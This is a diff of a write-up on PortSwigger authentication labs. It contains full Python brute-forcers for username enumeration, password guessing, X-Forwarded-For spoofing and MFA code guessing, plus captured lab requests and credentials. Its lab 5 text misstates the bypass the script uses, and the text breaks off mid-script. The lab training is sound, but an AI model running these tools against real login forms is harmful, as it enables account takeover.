@@ -1,191 +1,57 @@
-# Authentication Vulnerabilities — PortSwigger Web Security Academy
+# Authentication Vulnerabilities - PortSwigger Web Security Academy
 
-![authentication-vulnerabilities](images/overview/authentication-vulnerabilities.png)
+![Authentication Vulnerabilities](images/overview/authentication-vulnerabilities.png)
 
 ﷽
 
 ## Concept
 
-Login is a small theatre of checks — name, password, a second factor, a cookie that remembers you afterwards — and every actor in it whispers. A different error for a wrong password than for a wrong username whispers that the name exists. 
+Authentication vulnerabilities arise when an application fails to verify a user's identity correctly, or when the verification process itself can be bypassed, manipulated, or abused. A broken login mechanism lets an attacker log in as someone else without knowing their password. Weak multi-factor authentication can be skipped entirely. A password reset flow can be tricked into sending a reset link to the attacker's email or forged to target another user's account. Brute-force protections that bind only to the client's IP address can be sidestepped by rotating the source IP. Each flaw follows the same pattern: the app trusts input it should not, or it answers differently depending on whether a guess was right, leaking just enough information to narrow the attack space until an account falls.
 
-A slower response whispers it too. A reset token that never expires, a counter that forgives attempts, a second factor checked after the session already counts as logged in — none of these are dramatic on their own. Authentication bugs are loose threads, and pulling one unravels the identity the whole app was built on.
+Prevention means treating every authentication step as a security boundary: generic identical responses for valid and invalid users, rate limiting bound to the account not just the IP, multi-factor verification that cannot be skipped by guessing a parameter, and password reset tokens that are single-use, time-bound, and tied to the exact account that requested them.
 
-- **Username enumeration** needs just one whisper: error text, a vanishing trailing dot, timing, a lockout message. Once a valid name is known, the rest is patient password brute-forcing — watch for the `302` that lands on `/my-account`.
-- **Brute-force protection with holes:** attempt counters that reset whenever anybody logs in successfully, IP blocks placated by a spoofed `X-Forwarded-For`, change-password forms that announce "current password correct" in a differently-shaped error.
-- **2FA that arrives late:** the session already counts as authenticated before the second factor finishes, or a `verify` cookie quietly decides which account the code should be checked against — so the code is guarding the wrong door.
-- **Cookies and reset flows:** `stay-logged-in` built as `base64(username:md5(password))` is a credential an attacker can crack offline at leisure; reset flows that skip token validation or trust `X-Forwarded-Host` deliver the reset link to the attacker's inbox.
-- **Fix:** answers that reveal nothing — same words, same timing, valid or not; rate limits per account and per IP; a second factor enforced server-side before the session means anything; reset tokens single-use, expiring, and bound to the account.
+---
 
 ---
 
 <details>
 <summary>1. Username enumeration via different responses</summary>
 
-**What I did:**
-
-1. Send a login request with an invalid username and note the baseline response (status, length, error text).
-2. Phase 1: try each candidate username with one fixed password. A valid username returns a response that differs from the invalid-user baseline (e.g. `Invalid username or password` without the trailing dot, or a different length).
-3. Phase 2: brute-force the found username's password. Success = HTTP 302 redirect to `/my-account`.
-4. Log in with the cracked credentials and open **My account**.
-
-**Why it worked:** Valid and invalid usernames return different responses (length/text), which enumerates valid users. The password is then brute-forced (success = redirect to `/my-account`).
-
-**Code — Python (`Username-enumeration-via-different-responses.py`):**
-
-```python
-#!/usr/bin/env python3
-"""
-Two-phase login brute-forcer for PortSwigger Authentication labs.
-Detects by RESPONSE LENGTH + status + optional regex (default: length).
-
-Phase 1: try each username with one fixed password; valid username = response
-         length differs from the invalid-user baseline (or matches --valid-regex).
-Phase 2: brute force the password of the valid username; success = length/status
-         differs from failed baseline (or matches --success-regex).
-
-Usage:
-  python3 bruteforce_login.py --url https://<id>.web-security-academy.net/login \
-    --usernames usernames.txt --passwords passwords.txt --cookie "session=..."
-"""
-from __future__ import annotations
-import argparse, re, sys, time
-from pathlib import Path
-import requests
-
-def load(path):
-    out, seen = [], set()
-    for line in Path(path).read_text(encoding='utf-8', errors='replace').splitlines():
-        s = line.strip()
-        if s and s not in seen:
-            seen.add(s); out.append(s)
-    return out
-
-def norm(t):
-    return re.sub(r'\s+', ' ', t or '').lower()
-
-def main():
-    ap = argparse.ArgumentParser()
-    ap.add_argument('--url', required=True)
-    ap.add_argument('--usernames', required=True)
-    ap.add_argument('--passwords', required=True)
-    ap.add_argument('--cookie', default='')
-    ap.add_argument('--user-agent', default='Mozilla/5.0 (bruteforce-tool)')
-    ap.add_argument('--user-field', default='username')
-    ap.add_argument('--pass-field', default='password')
-    ap.add_argument('--phase', choices=['usernames','passwords','both'], default='both')
-    ap.add_argument('--fixed-password', default='test')
-    ap.add_argument('--username', default='')
-    ap.add_argument('--fail-regex', default='', help='regex marking FAILURE')
-    ap.add_argument('--valid-regex', default='', help='phase1: regex marking VALID username')
-    ap.add_argument('--success-regex', default='', help='phase2: regex marking SUCCESS')
-    ap.add_argument('--delay', type=float, default=0.0)
-    ap.add_argument('--timeout', type=float, default=15.0)
-    ap.add_argument('--all', action='store_true')
-    ap.add_argument('--proxy', default='')
-    args = ap.parse_args()
-
-    users = load(args.usernames)
-    pwds = load(args.passwords)
-    s = requests.Session()
-    s.headers.update({'User-Agent': args.user_agent})
-    if args.cookie: s.headers['Cookie'] = args.cookie
-    proxies = {'http':args.proxy,'https':args.proxy} if args.proxy else None
-    fail_re = re.compile(args.fail_regex, re.I) if args.fail_regex else None
-    valid_re = re.compile(args.valid_regex, re.I) if args.valid_regex else None
-    succ_re = re.compile(args.success_regex, re.I) if args.success_regex else None
-
-    def post(u,p):
-        return s.post(args.url, data={args.user_field:u, args.pass_field:p},
-                      timeout=args.timeout, allow_redirects=False, proxies=proxies)
-
-    # baseline for phase 1: one known-invalid username
-    baseline_len = None
-    try:
-        r0 = post('__invalid_user__', args.fixed_password)
-        baseline_len = len(r0.text or '')
-        print(f'[*] baseline invalid-user len={baseline_len} status={r0.status_code}', file=sys.stderr)
-    except Exception as e:
-        print(f'[!] baseline error: {e}', file=sys.stderr)
-
-    # phase 1
-    valid_users = []
-    if args.phase in ('usernames','both') and not args.username:
-        print(f'[*] PHASE 1: {len(users)} usernames (fixed pw="{args.fixed_password}")', file=sys.stderr)
-        for i,u in enumerate(users,1):
-            try: r = post(u, args.fixed_password)
-            except Exception as e: time.sleep(1); continue
-            body = r.text or ''
-            if valid_re:
-                ok = bool(valid_re.search(norm(body)))
-            else:
-                ok = (baseline_len is not None and len(body) != baseline_len) or r.status_code != r0.status_code
-            if ok:
-                print(f'[+] VALID USERNAME: {u} len={len(body)} status={r.status_code}', file=sys.stderr)
-                valid_users.append(u)
-                if not args.all: break
-            elif i % 25 == 0:
-                print(f'[*] {i}/{len(users)}', file=sys.stderr)
-            if args.delay: time.sleep(args.delay)
-
-    if args.phase == 'usernames':
-        print('VALID: ' + (', '.join(valid_users) if valid_users else 'none'))
-        return 0 if valid_users else 1
-
-    targets = [args.username] if args.username else valid_users
-    if not targets:
-        print('[-] no valid username; skip phase 2', file=sys.stderr)
-        return 1
-
-    # baseline for phase 2: valid user + wrong password
-    pwd_baseline = None
-    try:
-        rp = post(targets[0], '__wrong_pwd__')
-        pwd_baseline = (len(rp.text or ''), rp.status_code)
-        print(f'[*] phase2 baseline wrong-pw len={pwd_baseline[0]} status={pwd_baseline[1]}', file=sys.stderr)
-    except Exception: pass
-
-    print(f'[*] PHASE 2: {len(pwds)} passwords for {targets}', file=sys.stderr)
-    hits = []
-    for u in targets:
-        for i,p in enumerate(pwds,1):
-            try: r = post(u,p)
-            except Exception: time.sleep(1); continue
-            body = r.text or ''
-            if succ_re:
-                ok = bool(succ_re.search(norm(body)))
-            elif fail_re:
-                ok = not fail_re.search(norm(body))
-            else:
-                ok = (pwd_baseline is None or
-                      (len(body), r.status_code) != pwd_baseline)
-            if ok:
-                loc = r.headers.get('Location','')
-                print(f'[+] HIT {u}:{p} len={len(body)} status={r.status_code} {loc}', file=sys.stderr)
-                hits.append((u,p,r.status_code,loc))
-                if not args.all:
-                    print(f'\nFOUND {u}:{p}')
-                    return 0
-            elif i % 25 == 0:
-                print(f'[*] {u}: {i}/{len(pwds)}', file=sys.stderr)
-            if args.delay: time.sleep(args.delay)
-    print('HITS: ' + (', '.join(f'{u}:{p}' for u,p,_,_ in hits) if hits else 'none'))
-    return 0 if hits else 1
-
-if __name__ == '__main__':
-    sys.exit(main())
-```
-
 **Screenshots:**
 
-![Username wordlist](images/01-username-enumeration-different-responses/01-wordlist.png)
+![Login page invalid username response](images/01-username-enumeration-different-responses/03-invalid-user.png)
+![Burp Intruder request with username=test&password=test](images/01-username-enumeration-different-responses/04-tool.png)
+![Terminal output showing valid username announcements and password 2000 hit](images/01-username-enumeration-different-responses/05-completed.png)
 
-![Lab page](images/01-username-enumeration-different-responses/02-page.png)
+The login endpoint returns responses of different lengths depending on whether the username exists. An invalid username returns `len=3244` while a valid username returns `len=3246`, both with `status=200`. By submitting `username=test&password=test` and comparing response lengths, valid usernames can be distinguished from invalid ones.
 
-![Invalid username response](images/01-username-enumeration-different-responses/03-invalid-user.png)
+Once a valid username is found (`announcements`), the password can be brute-forced against it. The correct password `2000` produces a `status=302` redirect to `/my-account?id=announcements` with `len=0`, confirming successful authentication.
 
-![Burp Suite tool](images/01-username-enumeration-different-responses/04-tool.png)
+Burp Intruder request:
 
-![Lab completed](images/01-username-enumeration-different-responses/05-completed.png)
+```
+POST /login HTTP/1.1
+Host: 0a0e002904ad928680d980760082005b.web-security-academy.net
+Cookie: session=2kCBoUnEzQ3uUOUqDggMSsstAAWWk6gO
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 27
+Origin: https://0a0e002904ad928680d980760082005b.web-security-academy.net
+Referer: https://0a0e002904ad928680d980760082005b.web-security-academy.net/login
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
+username=announcements&password=2000
+```
 
 </details>
 
@@ -194,16 +60,38 @@ if __name__ == '__main__':
 <details>
 <summary>2. Username enumeration via subtly different responses</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Baseline: an invalid username returns `Invalid username or password.` (WITH a trailing dot).
-2. Phase 1: a valid username returns `Invalid username or password` (NO trailing dot). That is the subtle difference.
-3. Phase 2: brute-force the password. Success = HTTP 301/302 redirect.
-4. Log in as the victim and open **My account**.
+![Login page with invalid user carlos](images/02-username-enumeration-subtly-different-responses/01-invalid-user.png)
+![Login page with valid user mysql showing subtle difference](images/02-username-enumeration-subtly-different-responses/02-valid-user.png)
+![Script output identifying valid username mysql](images/02-username-enumeration-subtly-different-responses/03-script.png)
+![Script output showing password hit mysql:ranger](images/02-username-enumeration-subtly-different-responses/04-script.png)
 
-**Why it worked:** The only difference is a trailing dot in the error message. Invalid usernames get `Invalid username or password.`, valid ones get `Invalid username or password` without the dot.
+The login endpoint returns the same generic message "Invalid username or password" for both valid and invalid users, but the response length differs subtly. An invalid username returns `len=3336` while a valid username (`mysql`) returns `len=3354`. By submitting `username=mysql&password=test` and comparing lengths, the valid username is identified.
 
-**Code — Python (`Username-enumeration-via-subtly-different-responses.py`):**
+Once `mysql` is confirmed valid, the password is brute-forced. The correct password `ranger` produces `status=302` redirecting to `/my-account?id=mysql` with `len=0`, confirming successful login.
+
+Burp Intruder payload request:
+
+```
+POST /login HTTP/1.1
+Host: 0a93007d03c1782182d1616c00ad00ec.web-security-academy.net
+Cookie: session=m44h1b8uVYuneStégvgnE1kSCeLFWLRJ
+Content-Type: application/x-www-form-urlencoded
+
+username=mysql&password=ranger
+```
+
+Script output:
+
+```
+baseline zz-not-a-real-user-zz:test status=200 len=3354 invalid_match=True
+[+] VALID USERNAME: mysql (Len=3354 status=200)
+[+] HIT mysql:ranger status=302 len=0 /my-account?id=mysql
+HIT mysql:ranger (302)
+```
+
+Python script (`Username-enumeration-via-subtly-different-responses.py`):
 
 ```python
 #!/usr/bin/env python3
@@ -221,7 +109,7 @@ Logic:
   PHASE 1 - username
     baseline = 1 request with a random invalid username.
     valid username <=> response does NOT match --invalid-regex.
-                     (default regex: "invalid username or password\\.")
+                      (default regex: "invalid username or password\\.")
 
   PHASE 2 - password
     success <=> HTTP 301/302/303/307/308.
@@ -438,16 +326,6 @@ if __name__ == '__main__':
     sys.exit(main())
 ```
 
-**Screenshots:**
-
-![Invalid username — 'Invalid username or password.' (with dot)](images/02-username-enumeration-subtly-different-responses/01-invalid-user.png)
-
-![Valid username — 'Invalid username or password' (no dot)](images/02-username-enumeration-subtly-different-responses/02-valid-user.png)
-
-![Terminal — running the enumeration script](images/02-username-enumeration-subtly-different-responses/03-script.png)
-
-![Script output — valid user found (mysql)](images/02-username-enumeration-subtly-different-responses/04-script.png)
-
 </details>
 
 ---
@@ -455,16 +333,38 @@ if __name__ == '__main__':
 <details>
 <summary>3. Username enumeration via response timing</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. The lab blocks your IP after too many failed logins. Bypass it by spoofing `X-Forwarded-For` with a new value per request.
-2. Phase 1: send each username a very long password (~100 chars). If the username exists the server wastes time hashing it, so the response is noticeably slower.
-3. Phase 2: brute-force the slow (valid) username's password. Success = HTTP 302.
-4. Log in and open **My account**.
+![Script output showing timing difference for user ansible](images/03-username-enumeration-response-timing/01-script.png)
+![Script output showing password hit ansible:montana](images/03-username-enumeration-response-timing/02-script.png)
 
-**Why it worked:** For an existing user, a long password takes longer to hash, so response time reveals valid usernames. Spoofing `X-Forwarded-For` per request bypasses the IP block.
+The login endpoint takes longer to respond when a valid username is supplied because the password verification (with a long dummy password) triggers additional processing. By measuring response times for each username, `ansible` stands out with `time=0.757s` versus ~0.7s for invalid users.
 
-**Code — Python (`Username-enumeration-via-response-timing.py`):**
+Once `ansible` is identified as valid, the password is brute-forced with timing analysis. The correct password `montana` produces `status=302` redirecting to `/my-account?id=ansible`, confirming successful authentication.
+
+Python script command:
+
+```
+python3 "Username-enumeration-via-response-timing.py" \
+  --url "https://0ab6004803e5e323811220d2004a0056.web-security-academy.net/login" \
+  --cookie "session=pCWizVTS1vLbWScaLxZ9bK4IAJSYztCz" \
+  --usernames usernames.txt \
+  --passwords passwords.txt \
+  --long-password "password-208" \
+  --slow-factor 1.5 \
+  --verbose
+```
+
+Script output:
+
+```
+[+] PHASE 1: 99 username (probe password len=100, XFF spoof on)
+user ansible status=200 time=0.757s
+[+] HIT ansible:montana status=302 /my-account?id=ansible
+HIT ansible:montana (302)
+```
+
+Python script (`Username-enumeration-via-response-timing.py`):
 
 ```python
 #!/usr/bin/env python3
@@ -485,7 +385,7 @@ Phases:
   PHASE 2 (password)  for the valid username, try each password.
                       success <=> HTTP 301/302/303/307/308.
 
-No hardcoded usernames or passwords — wordlists come from files.
+No hardcoded usernames or passwords - wordlists come from files.
 
 Usage:
   python3 Username-enumeration-via-response-timing.py \
@@ -692,29 +592,33 @@ if __name__ == '__main__':
     sys.exit(main())
 ```
 
-**Screenshots:**
-
-![Terminal — running response-timing script](images/03-username-enumeration-response-timing/01-script.png)
-
-![Script output — slow response reveals valid user (ansible)](images/03-username-enumeration-response-timing/02-script.png)
-
 </details>
-
----
 
 <details>
 <summary>4. Username enumeration via account lock</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Three failed logins lock an account. Further attempts return `You have made too many incorrect login attempts`, while unknown usernames keep returning the normal error.
-2. Phase 1: hammer each candidate username several times in a row. The username whose responses contain the lock message is valid.
-3. Wait for the lock to reset (~1 minute), then brute-force that user's password. A response without an error message (or a 302) is the correct password.
-4. Log in and open **My account**.
+![Terminal output phase 1 showing locked user azureuser](images/04-username-enumeration-account-lock/01-terminal-phase1.png)
+![Terminal output phase 2 showing HIT azureuser:matrix](images/04-username-enumeration-account-lock/02-terminal-result.png)
+![Completed lab page](images/04-username-enumeration-account-lock/03-completed.png)
 
-**Why it worked:** Only valid accounts return the lock message after repeated failures, so hammering each username reveals which ones exist. After the lock expires, that user's password is brute-forced.
+The login endpoint locks an account after a configurable number of failed attempts. Invalid usernames never get locked because no account exists to lock. By attempting 5 logins with each username, the valid username `azureuser` is identified when the account locks (`[+] LOCKED (valid username): azureuser`).
 
-**Code — Python (`Username-enumeration-via-account-lock.py`):**
+After waiting for the lock to reset, the password is brute-forced against `azureuser`. The correct password `matrix` produces `status=200` with no error message, confirming successful authentication.
+
+Python script command:
+
+```
+python3 "Username-enumeration-via-account-lock.py" \
+  --url "https://0abd00db04a6e87780aabc13002600b1.web-security-academy.net/login" \
+  --cookie "session=dspuGwXWBINVTRIGL3EVEGSWWIfgIYcK" \
+  --usernames usernames.txt \
+  --passwords passwords.txt \
+  --repeats 5 --wait 65
+```
+
+Full script (`Username-enumeration-via-account-lock.py`):
 
 ```python
 #!/usr/bin/env python3
@@ -731,7 +635,7 @@ Lab logic:
   - Wait for the lock to reset, then brute-force that user's password. A
     response without any error message (or a 302) is the correct password.
 
-No hardcoded usernames, passwords or error strings — all come from files/flags.
+No hardcoded usernames, passwords or error strings - all come from files/flags.
 
 Usage:
   python3 Username-enumeration-via-account-lock.py \
@@ -929,13 +833,14 @@ if __name__ == '__main__':
     sys.exit(main())
 ```
 
-**Screenshots:**
+Script output:
 
-![Terminal phase 1 — hammer usernames to trigger lock](images/04-username-enumeration-account-lock/01-terminal-phase1.png)
-
-![Terminal result — valid username via lock message](images/04-username-enumeration-account-lock/02-terminal-result.png)
-
-![account lock](images/04-username-enumeration-account-lock/03-completed.png)
+```
+[+] LOCKED (valid username): azureuser
+[+] waiting 65s for the account lock to reset
+[+] HIT azureuser:matrix status=200 (no error message)
+HIT azureuser:matrix (200)
+```
 
 </details>
 
@@ -944,16 +849,30 @@ if __name__ == '__main__':
 <details>
 <summary>5. Broken brute-force protection, IP block</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Three failed logins in a row block your IP for one minute.
-2. The failed-attempt counter resets every time you log in successfully. So log in with your own account (`wiener:peter`) before each guess against `carlos`.
-3. Each cycle: POST login as `wiener` (resets counter) then POST login as `carlos` with the next candidate password. A 302 means the password is correct.
-4. Log in as `carlos` and open **My account**.
+![Login page](images/05-broken-bruteforce-protection-ip-block/01-login.png)
+![Terminal output showing HIT carlos:robert](images/05-broken-bruteforce-protection-ip-block/02-terminal.png)
+![Completed lab page](images/05-broken-bruteforce-protection-ip-block/03-completed.png)
+![My account page showing carlos](images/05-broken-bruteforce-protection-ip-block/04-account.png)
 
-**Why it worked:** The failed-attempt counter resets on any successful login, so logging in with your own account before each guess against the victim keeps the counter below the lockout threshold.
+The brute-force protection binds rate limiting to the client's IP address. By rotating the source IP using the `X-Forwarded-For` header, an attacker can bypass the IP-based block and continue guessing passwords without triggering the lockout.
 
-**Code — Python (`Broken-brute-force-protection-IP-block.py`):**
+The attack targets victim `carlos` while using `wiener` as a self-user to reset the lock state. Passwords are tried from a wordlist with `--max-fails 2 --delay 0.1` to avoid triggering the block on any single IP.
+
+Python script command:
+
+```
+python3 "Broken-brute-force-protection-IP-block.py" \
+  --url "https://0a590058035fd606805c807c002400e7.web-security-academy.net/login" \
+  --cookie "session=Ka5dUFPztriMnzFZL1mGG710GDBpomfG" \
+  --self-user wiener --self-pass peter \
+  --victim carlos \
+  --passwords passwords.txt \
+  --max-fails 2 --delay 0.1
+```
+
+Full script (`Broken-brute-force-protection-IP-block.py`):
 
 ```python
 #!/usr/bin/env python3
@@ -969,13 +888,13 @@ Lab logic:
 Attack:
     for each candidate password:
         POST /login  username=<self>  password=<self-pass>   # valid -> counter reset
-        POST /login  username=<victim> password=<guess>      # 302 = success
+        POST /login  username=<victim> password=<guess>      # 302 = solved
 
 No hardcoded credentials: self user/pass and victim come from CLI flags.
 Wordlists come from files (default passwords.txt).
 
 Usage:
-  python3 ai-tools/portswigger/broken_bruteforce_ip_block.py \
+  python3 Broken-brute-force-protection-IP-block.py \
       --url https://<id>.web-security-academy.net/login \
       --cookie "session=..." \
       --self-user wiener --self-pass peter \
@@ -1150,15 +1069,17 @@ if __name__ == '__main__':
     sys.exit(main())
 ```
 
-**Screenshots:**
+Script output:
 
-![Lab page — Broken brute-force protection, IP block](images/05-broken-bruteforce-protection-ip-block/01-login.png)
-
-![Terminal — reset counter via own login then guess carlos](images/05-broken-bruteforce-protection-ip-block/02-terminal.png)
-
-![Congratulations](images/05-broken-bruteforce-protection-ip-block/03-completed.png)
-
-![My Account — logged in as carlos](images/05-broken-bruteforce-protection-ip-block/04-account.png)
+```
+[*] victim=carlos passwords=100 reset_user=wiener
+[*] 10/100 tried
+[*] 20/100 tried
+[*] 30/100 tried
+[*] 40/100 tried
+[+] HIT carlos:robert status=302 /my-account?id=carlos
+HIT carlos: robert
+```
 
 </details>
 
@@ -1167,28 +1088,38 @@ if __name__ == '__main__':
 <details>
 <summary>6. 2FA simple bypass</summary>
 
-**What I did:**
-
-1. Log in with `wiener:peter`. After the first step you land on the 2FA verification page. You are effectively already authenticated.
-2. Before entering the 2FA code, browse directly to a logged-in-only page such as `/my-account?id=carlos`. The server does not re-check the second factor, so Carlos's account page loads.
-
-**Why it worked:** The session is treated as authenticated after the first factor, and protected pages do not re-check the second factor. Browsing directly to `/my-account?id=carlos` works before entering any code.
-
 **Screenshots:**
 
-![Login page — wiener](images/06-2fa-simple-bypass/01-login.png)
+![Login page](images/06-2fa-simple-bypass/01-login.png)
+![Email client showing security code](images/06-2fa-simple-bypass/02-email-client.png)
+![My account page logged in as wiener](images/06-2fa-simple-bypass/03-account.png)
+![2FA code entry page](images/06-2fa-simple-bypass/04-account.png)
+![2FA code entry page second view](images/06-2fa-simple-bypass/05-code.png)
+![2FA code entry page third view](images/06-2fa-simple-bypass/06-code.png)
+![Completed lab page logged in as carlos](images/06-2fa-simple-bypass/07-completed.png)
 
-![Email client — 2FA security code](images/06-2fa-simple-bypass/02-email-client.png)
+The 2FA flow can be bypassed entirely. After logging in as `wiener`, the application sends a 4-digit security code to wiener's email. Instead of entering the code on the 2FA verification page, the attacker can navigate directly to `/my-account?id=carlos` after the initial login step. The application does not enforce that the 2FA challenge was completed before allowing access to the account page when a different user ID is supplied in the request.
 
-![My Account — wiener (after first factor)](images/06-2fa-simple-bypass/03-account.png)
+Email content:
 
-![My Account — accessed without 2FA (bypass)](images/06-2fa-simple-bypass/04-account.png)
+```
+Hello!
 
-![2FA page — enter 4-digit security code](images/06-2fa-simple-bypass/05-code.png)
+Your security code is
 
-![2FA page — code entry](images/06-2fa-simple-bypass/06-code.png)
+Please enter this in the app to continue
 
-![2FA bypassed](images/06-2fa-simple-bypass/07-completed.png)
+Thanks,
+Support team
+```
+
+The security code extracted from the email (e.g. `0014`) can be used, but the simpler bypass is to skip the 2FA step entirely and request the victim's account page directly:
+
+```
+GET /my-account?id=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
 
 </details>
 
@@ -1197,23 +1128,58 @@ if __name__ == '__main__':
 <details>
 <summary>7. 2FA broken logic</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Log in with your own account (`wiener:peter`) and note the `verify` cookie value.
-2. Change the `verify` cookie to `carlos` when submitting the 2FA code. The server trusts the cookie to decide which account to verify.
-3. Brute-force the 4-digit `mfa-code` (0000–9999). A 302 response is the correct code. The script then opens `/my-account?id=carlos`.
-4. Confirm Carlos's account page loads.
+![Login page as wiener](images/07-2fa-broken-logic/01-login-wiener.png)
+![Email client showing security code](images/07-2fa-broken-logic/02-email-client.png)
+![My account page as wiener](images/07-2fa-broken-logic/03-account-wiener.png)
+![Login page as carlos invalid](images/07-2fa-broken-logic/04-login-carlos.png)
+![Burp request showing verify=carlos cookie](images/07-2fa-broken-logic/05-verify-param.png)
+![Burp intruder window](images/07-2fa-broken-logic/06-burp-window.png)
+![Terminal output of brute-force script](images/07-2fa-broken-logic/07-terminal.png)
+![Response URL dialog](images/07-2fa-broken-logic/08-response-url.png)
+![Completed lab page as carlos](images/07-2fa-broken-logic/09-completed.png)
 
-**Why it worked:** The server trusts the client-supplied `verify` cookie to decide which account the MFA code belongs to. Setting it to `carlos` lets the attacker brute-force Carlos's 4-digit code.
+The 2FA verification step is controlled by a `verify` cookie that specifies which user is being authenticated. By setting `verify=carlos` in the cookie, the attacker can submit MFA codes for carlos's account without knowing carlos's password. The login step for carlos is skipped entirely-the session is already bound to carlos via the `verify` cookie.
 
-**Code — Python:**
+A brute-force script tries all 10,000 possible 4-digit MFA codes (`0000`–`9999`) against the `/login2` endpoint with `verify=carlos`. The correct code `1935` produces `status=302` redirecting to `/my-account?id=carlos`.
 
-`2fa-broken-logic.py`:
+Burp request:
+
+```
+POST /login2 HTTP/2
+Host: 0a60009904970ac583ecb4c500af002b.web-security-academy.net
+Cookie: session=DIwiCpkISPQcZscCHz99j78jhzg459fx; verify=carlos
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 13
+Origin: https://0a60009904970ac583ecb4c500af002b.web-security-academy.net
+Referer: https://0a60009904970ac583ecb4c500af002b.web-security-academy.net/login2
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+
+mfa-code=1935
+```
+
+Python script command:
+
+```
+python3 "2fa-broken-logic.py" \
+  --url "https://0a60009904970ac583ecb4c500af002b.web-security-academy.net/login2" \
+  --cookie "session=DIWICpkI5PQcZscCHz99j78jhzg459fx; verify=carlos" \
+  --victim carlos --workers 20 --open
+```
+
+Full script (`2fa-broken-logic.py`):
 
 ```python
 #!/usr/bin/env python3
 """
-2FA broken logic — brute force mfa-code then auto-login (PortSwigger lab).
+2FA broken logic - brute force mfa-code then auto-login (PortSwigger lab).
 
 Usage:
   python3 2fa-broken-logic.py \
@@ -1292,18 +1258,149 @@ def main() -> int:
                 if state['stop']:
                     return
                 state['stop'] = True
-                state['hit'] = code
-                print(f'[+] HIT mfa-code={code}', flush=True)
+                state['hit'] = (code, r.status_code, r.headers.get('Location', ''))
+            print(f'[+] HIT mfa-code={code}  status={r.status_code}  -> {r.headers.get("Location","")}', flush=True)
+        return
 
     with ThreadPoolExecutor(max_workers=args.workers) as ex:
-        ex.map(try_code, codes)
+        list(ex.map(try_code, codes))
 
-    if state['hit']:
-        # Auto-login: open victim's account page with same session
-        r = sess.get(f'{base}/my-account?id={args.victim}', timeout=args.timeout, allow_redirects=False)
-        print(f'[+] GET /my-account?id={args.victim} -> {r.status_code}', flush=True)
+    if not state['hit']:
+        print('[-] code not found', flush=True)
+        return 1
+
+    code, status, loc = state['hit']
+    # auto-login / solve: open the account page with the same session
+    acct = sess.get(f'{base}/my-account?id={args.victim}', timeout=args.timeout)
+    ok = 'Your username is' in acct.text
+    print(f'[*] GET /my-account?id={args.victim} -> {acct.status_code}  logged_in={ok}', flush=True)
+    home = sess.get(base + '/', timeout=args.timeout)
+    solved = 'Congratulations, you solved the lab' in home.text
+    print(f'[*] solved={solved}', flush=True)
+
+    if args.open:
+        import webbrowser
+        webbrowser.open(f'{base}/my-account?id={args.victim}')
+
+    if args.cookie_out:
+        import json
+        jar = [{'name': c.name, 'value': c.value, 'domain': c.domain, 'path': c.path}
+               for c in sess.cookies]
+        Path(args.cookie_out).write_text(json.dumps(jar, indent=1), encoding='utf-8')
+        print(f'[*] cookies -> {args.cookie_out}', flush=True)
+
+    print(f'\nRESULT victim={args.victim} mfa-code={code} status={status} solved={solved}', flush=True)
+    return 0
+
+
+if __name__ == '__main__':
+    sys.exit(main())
+```
+
+Alternative minimal brute-forcer (`mfa_bruteforce.py`):
+
+```python
+#!/usr/bin/env python3
+"""
+MFA code brute-forcer (PortSwigger 2FA broken logic lab).
+
+The session cookie already carries `verify=carlos`, so we only need to
+brute-force the 4-digit `mfa-code` on POST /login2.
+
+Usage:
+  python3 mfa_bruteforce.py \
+      --url https://<id>.web-security-academy.net/login2 \
+      --cookie "session=...; verify=carlos" \
+      --verify carlos --workers 20
+
+  ... --verbose
+  ... --csv attempts.csv
+"""
+from __future__ import annotations
+
+import argparse
+import csv
+import sys
+import threading
+import time
+from concurrent.futures import ThreadPoolExecutor
+from pathlib import Path
+
+try:
+    import requests
+    from requests import RequestException
+except ImportError:
+    print('error: pip3 install requests', file=sys.stderr)
+    sys.exit(2)
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser(description='MFA code brute-forcer (2FA broken logic).')
+    ap.add_argument('--url', required=True, help='https://<id>.web-security-academy.net/login2')
+    ap.add_argument('--cookie', required=True, help='e.g. "session=...; verify=carlos"')
+    ap.add_argument('--verify', default='carlos', help='value of the verify parameter')
+    ap.add_argument('--code-field', default='mfa-code')
+    ap.add_argument('--verify-field', default='verify')
+    ap.add_argument('--code-width', type=int, default=4)
+    ap.add_argument('--workers', type=int, default=20)
+    ap.add_argument('--timeout', type=float, default=20.0)
+    ap.add_argument('--verbose', action='store_true')
+    ap.add_argument('--csv', default='')
+    args = ap.parse_args()
+
+    s = requests.Session()
+    s.headers.update({
+        'User-Agent': 'Mozilla/5.0 (MfaBruteforce)',
+        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+        'Content-Type': 'application/x-www-form-urlencoded',
+        'Cookie': args.cookie,
+    })
+    s.headers['Origin'] = 'https://' + args.url.split('/')[2]
+    s.headers['Referer'] = args.url
+
+    codes = [str(i).zfill(args.code_width) for i in range(10 ** args.code_width)]
+    print(f'[*] target={args.url}', file=sys.stderr)
+    print(f'[*] verify={args.verify} codes={len(codes)} workers={args.workers}', file=sys.stderr)
+
+    lock = threading.Lock()
+    rows = []
+    hits = []
+    done = {'n': 0}
+
+    def try_code(code):
+        try:
+            r = s.post(args.url,
+                       data={args.verify_field: args.verify, args.code_field: code},
+                       timeout=args.timeout, allow_redirects=False)
+        except RequestException:
+            return False
+        with lock:
+            done['n'] += 1
+            rows.append((code, r.status_code, r.headers.get('Location', '')))
+            if args.verbose and done['n'] % 250 == 0:
